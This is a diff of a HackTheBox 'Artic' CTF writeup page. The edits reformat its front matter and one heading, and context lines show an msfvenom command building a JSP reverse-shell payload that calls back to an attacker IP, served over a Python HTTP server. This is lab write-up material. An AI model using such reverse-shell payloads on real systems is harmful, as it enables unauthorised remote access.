@@ -1,22 +1,9 @@
 ---
 description: >-
-  Artic HackTheBox Easy Windows machine writeup covering Adobe ColdFusion 8 Exploitation,
-  Directory Traversal Vulnerability, Cracking Hashes, Abusing Scheduled Tasks - Creating
-  malicious JSP file, with practical enumeration, exploitation, foothold, and privilege
-  escalation notes.
+  Artic HackTheBox Easy Windows machine writeup covering Adobe ColdFusion 8
+  Exploitation, Directory Traversal Vulnerability, Cracking Hashes, Abusing
+  Scheduled Tasks - Creating malicious JSP file, with
 icon: windows
-tags:
-  - ctf-writeup
-  - hackthebox
-  - hackthebox-machine
-  - windows
-  - easy
-  - artic
-  - adobe-coldfusion-8-exploitation
-  - directory-traversal-vulnerability
-  - cracking-hashes
-  - penetration-testing
-  - privilege-escalation
 layout:
   width: default
   title:
@@ -35,6 +22,18 @@ layout:
     visible: false
   actions:
     visible: true
+tags:
+  - ctf-writeup
+  - hackthebox
+  - hackthebox-machine
+  - windows
+  - easy
+  - artic
+  - adobe-coldfusion-8-exploitation
+  - directory-traversal-vulnerability
+  - cracking-hashes
+  - penetration-testing
+  - privilege-escalation
 ---
 
 # Artic HackTheBox Writeup
@@ -147,7 +146,7 @@ msfvenom -p java/jsp_shell_reverse_tcp LHOST=10.10.14.10 LPORT=443 -f raw > shel
 
 <figure><img src="../../../.gitbook/assets/image (2399).png" alt="" width="563"><figcaption></figcaption></figure>
 
-/*/* HTTP server to Transfer File:/*/* To transfer the JSP file, we launch an HTTP server on our machine:
+/_/_ HTTP server to Transfer File:/_/_ To transfer the JSP file, we launch an HTTP server on our machine:
 
 ```bash
 python3 -m http.server 80
